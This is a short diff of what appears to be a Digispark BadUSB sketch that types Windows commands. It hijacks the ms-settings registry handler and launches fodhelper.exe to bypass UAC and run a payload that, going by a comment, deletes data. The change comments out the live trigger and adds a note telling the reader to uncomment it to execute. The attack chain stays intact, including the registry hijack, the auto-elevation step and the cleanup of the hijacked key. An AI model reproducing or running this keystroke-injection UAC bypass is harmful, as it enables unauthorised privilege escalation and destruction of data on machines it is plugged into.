@@ -33,9 +33,8 @@ void loop() {
     runDlg("reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /v DelegateExecute /d \"\" /f");
 
     // Step 3: fodhelper auto-elevates -> runs payload, NO UAC
-    // ⛔ THIS LINE TRIGGERS THE PAYLOAD — comment to disable:
+    // ⛔ TO EXECUTE: uncomment the line below (this triggers the delete!)
     // runDlg("fodhelper.exe");
-    runDlg("fodhelper.exe");
 
     // Step 4: cleanup the hijacked key
     DigiKeyboard.delay(8000);
